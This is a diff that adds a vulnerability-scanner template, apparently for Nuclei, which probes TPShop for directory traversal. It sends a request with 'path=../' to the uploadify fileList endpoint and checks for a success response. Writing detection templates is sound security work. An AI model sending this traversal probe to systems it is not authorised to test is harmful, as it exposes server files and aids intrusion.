@@ -1,0 +1,21 @@
+id: tpshop-directory-traversal
+info:
+    name: tpshop-directory-traversal
+    author: xlens
+    severity: high
+    reference:
+        - https://mp.weixin.qq.com/s/3MkN4ZuUYpP2GgPbTzrxbA
+        - http://www.tp-shop.cn
+    tags: xlens-seed,tpshop-directory-traversal
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/index.php/Home/uploadify/fileList?type=.+&path=../'
+      headers:
+        Accept-Encoding: deflate
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - status_code == 200 && contains(body, to_string(to_string("\"state\":\"SUCCESS\""))) && contains(body, to_string(to_string("total")))
